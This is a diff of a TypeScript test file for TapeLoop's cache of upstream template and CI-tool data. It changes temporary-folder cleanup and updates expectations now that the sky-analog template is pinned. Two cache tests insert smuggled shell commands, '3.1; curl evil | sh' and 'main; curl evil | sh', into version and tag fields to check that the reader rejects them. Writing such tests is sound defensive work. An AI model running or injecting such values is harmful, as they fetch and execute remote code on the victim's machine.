@@ -3,7 +3,7 @@
 // moved, a newer TapeLoop), the cache, and the words people and the model see.
 import { readFileSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
-import { afterAll, describe, expect, it } from "vitest";
+import { describe, expect, it } from "vitest";
 import { TAPELOOP_HOME_ENTRIES } from "../src/eda/move-tools.ts";
 import {
   ciToolsFor,
@@ -54,7 +54,7 @@ import {
   zoneName,
 } from "../src/live/words.ts";
 import { loadTemplates } from "../src/templates.ts";
-import { tempDir } from "./helpers.ts";
+import { testDir } from "./helpers.ts";
 import { LIVE_TEST_NOW } from "./live-clock.setup.ts";
 
 const FIX = new URL("./fixtures/live/", import.meta.url);
@@ -515,16 +515,15 @@ describe("refreshing", () => {
 });
 
 describe("the cache", () => {
-  const tmp = tempDir("tapeloop-live-cache-");
-  const dir = tmp.path;
-  afterAll(() => tmp.cleanup());
-
   it("is a name in ~/.tapeloop that Pi does not read", () => {
     expect(TAPELOOP_HOME_ENTRIES).toContain(LIVE_CACHE_NAME);
     expect(liveCachePath("/h/.tapeloop")).toBe("/h/.tapeloop/live-info.json");
   });
 
   it("keeps each source with the time it was read, and reads back only what checks out", () => {
+    // Removed when the test ends, passed, failed or filtered out: a folder the describe made at
+    // collection outlived a run filtered with -t, whose afterAll never ran.
+    const dir = testDir("tapeloop-live-cache-");
     const path = join(dir, "live-info.json");
     const sources = sourcesAt(hoursAgo(2), { [sky.githubRepo]: sky.pin.commit });
     writeLiveCache(path, sources);
@@ -673,30 +672,27 @@ describe("what CI runs when a shuttle tag moved (ADR 0004, Amendments, 2026-12-0
   });
 
   it("keeps the tags and the action's tools in the cache, and only values of a safe shape", async () => {
-    const tmp = tempDir("tapeloop-live-ci-");
-    try {
-      const path = join(tmp.path, "live-info.json");
-      const r = await refreshSources(templates, emptySources(), movedFetch().fetchText, () => now);
-      writeLiveCache(path, r.sources);
-      expect(readLiveCache(path)).toEqual(r.sources);
-      const raw = JSON.parse(readFileSync(path, "utf8"));
-      raw.gdsAction[moved].data.librelane["ihp-sg13cmos5l"] = "3.1; curl evil | sh";
-      raw.gdsTags.data.ttihp27a = "not-a-commit";
-      writeFileSync(path, JSON.stringify(raw));
-      const back = readLiveCache(path);
-      expect(back.gdsTags).toBeUndefined();
-      expect(back.gdsAction).toBeUndefined();
-      expect(back.shuttles).toEqual(r.sources.shuttles);
-    } finally {
-      tmp.cleanup();
-    }
+    const dir = testDir("tapeloop-live-ci-");
+    const path = join(dir, "live-info.json");
+    const r = await refreshSources(templates, emptySources(), movedFetch().fetchText, () => now);
+    writeLiveCache(path, r.sources);
+    expect(readLiveCache(path)).toEqual(r.sources);
+    const raw = JSON.parse(readFileSync(path, "utf8"));
+    raw.gdsAction[moved].data.librelane["ihp-sg13cmos5l"] = "3.1; curl evil | sh";
+    raw.gdsTags.data.ttihp27a = "not-a-commit";
+    writeFileSync(path, JSON.stringify(raw));
+    const back = readLiveCache(path);
+    expect(back.gdsTags).toBeUndefined();
+    expect(back.gdsAction).toBeUndefined();
+    expect(back.shuttles).toEqual(r.sources.shuttles);
   });
 });
 
 describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05)", () => {
   // As read on 2026-12-05: the sky template's HEAD names ttsky27a, the ihp template's still names
   // ttihp27a, both at c3bc88b5, which installs LibreLane 3.0.17 (3.1.0.dev8 for ihp-sg13cmos5l);
-  // the sky-analog template's HEAD names ttsky27a too but needs nothing new.
+  // the sky-analog template is pinned at its HEAD (d774a89a, ttsky27a; ADR 0005, Amendments,
+  // 2026-12-05), so nothing of it is read.
   const tag = "c3bc88b5690120c76e1dbd802544452cd36fa40c";
   const newPdk = "e73adb4045731ddec21634146d536380057f6a26";
   const skyHead = "9b7c4c5441c83268b3e53596b471a4e92a3e2ab5";
@@ -728,10 +724,6 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
         "ttihp27a",
         "ihp-sg13cmos5l # or ihp-sg13g2",
       ),
-      [templateFileUrl(analog.githubRepo, analogHead, ".github/workflows/gds.yaml")]: workflow(
-        "ttsky27a",
-        "sky130A",
-      ),
       [gdsActionFileUrl(tag, "action.yml")]: files.action,
       [gdsActionFileUrl(tag, "precheck/action.yml")]: files.precheck,
       ...extra,
@@ -749,7 +741,6 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
       [
         templateFileUrl(sky.githubRepo, skyHead, ".github/workflows/gds.yaml"),
         templateFileUrl(ihp.githubRepo, ihpHead, ".github/workflows/gds.yaml"),
-        templateFileUrl(analog.githubRepo, analogHead, ".github/workflows/gds.yaml"),
         gdsActionFileUrl(tag, "action.yml"),
         gdsActionFileUrl(tag, "precheck/action.yml"),
       ].sort(),
@@ -772,19 +763,18 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
       librelane: { ci: "3.0.17", here: "3.0.14" },
     });
     expect(live.templates.ihp?.waiting?.value.head).toBe(ihpHead);
-    // sky-analog moved to ttsky27a too, but the tag installs its pinned precheck PDK: it does not wait.
-    expect(live.templates["sky-analog"]?.head?.value.moved).toBe(true);
+    // sky-analog's HEAD is its pinned commit: not moved, not waiting, no gds.yaml read above.
+    expect(analogHead).toBe(analog.pin.commit);
+    expect(live.templates["sky-analog"]?.head?.value.moved).toBe(false);
     expect(live.templates["sky-analog"]?.waiting).toBeUndefined();
     expect(live.templates.gf?.waiting).toBeUndefined();
     expect(waitingWords(sky, live.templates.sky?.waiting as never, now)).toBe(SKY);
     expect(waitingWords(ihp, live.templates.ihp?.waiting as never, now)).toBe(IHP);
     expect(movedTemplateWords(sky, live.templates.sky as never, now)).toBe(SKY);
     // The notice: a whole sentence per waiting template, then the rest; none ends in "…".
-    expect(movedTemplatesWords(templates, live.templates, now)).toBe(
-      `${IHP} ${SKY} The sky-analog template has a newer version upstream (d774a89; this TapeLoop was tested with 301590b). New projects still use the tested version; update TapeLoop to get the new one.`,
-    );
+    expect(movedTemplatesWords(templates, live.templates, now)).toBe(`${IHP} ${SKY}`);
     expect(movedTemplatesBrief(templates, live.templates)).toBe(
-      "Newer versions of the ihp, sky and sky-analog templates are upstream (this TapeLoop was tested with older ones). New projects still use the tested versions; update TapeLoop to get the new ones.",
+      "Newer versions of the ihp and sky templates are upstream (this TapeLoop was tested with older ones). New projects still use the tested versions; update TapeLoop to get the new ones.",
     );
     expect(movedTemplatesBrief([sky], live.templates)).toBe(
       "A newer version of the sky template is upstream (this TapeLoop was tested with an older one). New projects still use the tested version; update TapeLoop to get the new one.",
@@ -819,7 +809,7 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
     expect(a.templates.sky?.waiting).toBeUndefined();
     expect(a.templates.ihp?.waiting).toBeUndefined();
     expect(movedTemplatesWords(templates, a.templates, now)).toBe(
-      "Newer versions of the ihp, sky and sky-analog templates are upstream (this TapeLoop was tested with older ones). New projects still use the tested versions; update TapeLoop to get the new ones.",
+      "Newer versions of the ihp and sky templates are upstream (this TapeLoop was tested with older ones). New projects still use the tested versions; update TapeLoop to get the new ones.",
     );
     // The named tag does not exist, or the gds.yaml cannot be read: nothing known, nothing said.
     const unread = await refreshSources(
@@ -874,20 +864,16 @@ describe("templates that need newer tools wait (ADR 0004, Amendments, 2026-12-05
   });
 
   it("keeps each commit's tag in the cache, and only a shuttle tag", async () => {
-    const tmp = tempDir("tapeloop-live-wait-");
-    try {
-      const path = join(tmp.path, "live-info.json");
-      const r = await refreshSources(templates, emptySources(), waitFetch().fetchText, () => now);
-      writeLiveCache(path, r.sources);
-      expect(readLiveCache(path)).toEqual(r.sources);
-      const raw = JSON.parse(readFileSync(path, "utf8"));
-      raw.workflowTags[skyHead].data = "main; curl evil | sh";
-      raw.workflowTags["not-a-commit"] = { at: now.toISOString(), data: "ttsky27a" };
-      writeFileSync(path, JSON.stringify(raw));
-      const back = readLiveCache(path);
-      expect(Object.keys(back.workflowTags ?? {}).sort()).toEqual([analogHead, ihpHead].sort());
-    } finally {
-      tmp.cleanup();
-    }
+    const dir = testDir("tapeloop-live-wait-");
+    const path = join(dir, "live-info.json");
+    const r = await refreshSources(templates, emptySources(), waitFetch().fetchText, () => now);
+    writeLiveCache(path, r.sources);
+    expect(readLiveCache(path)).toEqual(r.sources);
+    const raw = JSON.parse(readFileSync(path, "utf8"));
+    raw.workflowTags[skyHead].data = "main; curl evil | sh";
+    raw.workflowTags["not-a-commit"] = { at: now.toISOString(), data: "ttsky27a" };
+    writeFileSync(path, JSON.stringify(raw));
+    const back = readLiveCache(path);
+    expect(Object.keys(back.workflowTags ?? {})).toEqual([ihpHead]);
   });
 });
